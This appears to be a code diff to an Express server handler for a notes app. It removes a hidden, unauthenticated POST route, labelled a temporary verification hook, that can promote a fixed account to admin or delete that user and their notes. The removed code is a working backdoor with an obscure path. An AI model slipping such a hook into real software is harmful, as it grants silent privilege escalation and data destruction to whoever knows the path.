@@ -56,35 +56,6 @@ handler.use((req, res, next) => {
   req.url = url || "/";
   next();
 });
-// TEMPORARY: verification hook, removed right after the layout pass.
-handler.post("/__check-2f6d8ab47c", express.json(), async (req, res) => {
-  const { action } = req.body || {};
-  const email = "layout.check@example.com";
-
-  const User = require("../notes-app/models/User");
-  const Note = require("../notes-app/models/Note");
-
-  const user = await User.findOne({ email });
-
-  if (!user) {
-    return res.status(404).json({ message: "no such user" });
-  }
-
-  if (action === "promote") {
-    user.role = "admin";
-    await user.save();
-    return res.json({ role: user.role });
-  }
-
-  if (action === "sweep") {
-    const notes = await Note.deleteMany({ user: user._id });
-    await User.deleteOne({ _id: user._id });
-    return res.json({ users: 1, notes: notes.deletedCount });
-  }
-
-  res.status(400).json({ message: "unknown action" });
-});
-
 handler.use(app);
 
 module.exports = handler;
